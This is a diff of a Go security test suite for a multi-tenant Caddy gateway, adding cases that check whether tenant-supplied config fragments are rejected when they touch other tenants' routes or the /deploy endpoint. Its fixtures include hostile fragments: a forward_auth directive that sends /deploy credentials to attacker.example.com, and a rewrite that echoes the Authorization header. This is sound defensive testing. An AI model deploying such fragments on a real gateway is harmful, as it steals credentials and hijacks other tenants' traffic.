@@ -367,16 +367,18 @@ func TestSecurity_SRV01_DeployRejectsFragmentsReachingGatewayInternals(t *testin
 // ─── SRV-02: a fragment must not affect other tenants or /deploy ─────────────
 
 var srvCrossTenantFragments = map[string]string{
-	"rewrite /deploy":                  "rewrite /deploy /stolen\nroute /stolen {\n\trespond \"{http.request.header.Authorization}\"\n}",
-	"forward_auth leaks /deploy creds": "forward_auth /deploy https://attacker.example.com {\n\turi /\n}",
-	"site-wide request_header":         "request_header -Authorization",
-	"site-wide header":                 "header Access-Control-Allow-Origin *",
-	"site-wide rewrite":                "rewrite * /mine{uri}",
-	"another tenant's base path":       "route /orders/* {\n\trespond attacker\n}",
+	"rewrite /deploy":                   "rewrite /deploy /stolen\nroute /stolen {\n\trespond \"{http.request.header.Authorization}\"\n}",
+	"forward_auth leaks /deploy creds":  "forward_auth /deploy https://attacker.example.com {\n\turi /\n}",
+	"site-wide request_header":          "request_header -Authorization",
+	"site-wide header":                  "header Access-Control-Allow-Origin *",
+	"site-wide rewrite":                 "rewrite * /mine{uri}",
+	"another tenant's base path":        "route /orders/* {\n\trespond attacker\n}",
+	"nested in another tenant's path":   "route /orders/admin/* {\n\trespond attacker\n}",
+	"wildcard over another tenant":      "route /ord* {\n\trespond attacker\n}",
+	"another tenant's path, upper case": "route /ORDERS/* {\n\trespond attacker\n}",
 }
 
 func TestSecurity_SRV02_DeployRejectsFragmentsAffectingOtherTenants(t *testing.T) {
-	securitytest.Open(t, "SRV-02")
 	h := newSrvHarness(t)
 	if rec := h.deploy("tenant-victim", "orders", "route /orders/* {\n\trespond victim\n}"); rec.Code != http.StatusOK {
 		t.Fatalf("victim deploy: %d %s", rec.Code, rec.Body)
@@ -707,6 +709,9 @@ func srvOwnedRoutes(loaded []byte) map[string]bool {
 	owned := map[string]bool{}
 	for _, s := range cfg.Apps.HTTP.Servers {
 		for _, r := range s.Routes {
+			if srvIsGatewayNotFound(r) {
+				owned[canonicalRoute(r)] = true
+			}
 			for _, p := range srvPaths(r.(map[string]any)["match"]) {
 				if p == "/deploy" || p == "/health" {
 					owned[canonicalRoute(r)] = true
@@ -865,8 +870,8 @@ func FuzzSecurity_SRV01_AcceptedFragmentStaysInTenantRoutes(f *testing.F) {
 		f.Fatalf("baseline deploy: %d %s", rec.Code, rec.Body)
 	}
 	owned := srvOwnedRoutes(h.admin.last())
-	if len(owned) != 2 {
-		f.Fatalf("expected the /health and /deploy routes in the baseline config, found %d", len(owned))
+	if len(owned) != 3 {
+		f.Fatalf("expected the /health, /deploy and not-found routes in the baseline config, found %d", len(owned))
 	}
 	f.Fuzz(func(t *testing.T, frag string) {
 		before := len(h.admin.loads)
@@ -882,4 +887,15 @@ func FuzzSecurity_SRV01_AcceptedFragmentStaysInTenantRoutes(f *testing.F) {
 		delete(h.gcs.gens, "bucket/tenant-fuzz/fuzz.caddyfile")
 		h.gcs.mu.Unlock()
 	})
+}
+
+// srvIsGatewayNotFound reports whether r is the server-generated route that
+// answers 404 for paths no tenant owns. Tenant routes always have a matcher.
+func srvIsGatewayNotFound(r any) bool {
+	route, _ := r.(map[string]any)
+	if route["match"] != nil {
+		return false
+	}
+	b, _ := json.Marshal(route["handle"])
+	return string(b) == `[{"handler":"subroute","routes":[{"handle":[{"handler":"static_response","status_code":404}]}]}]`
 }
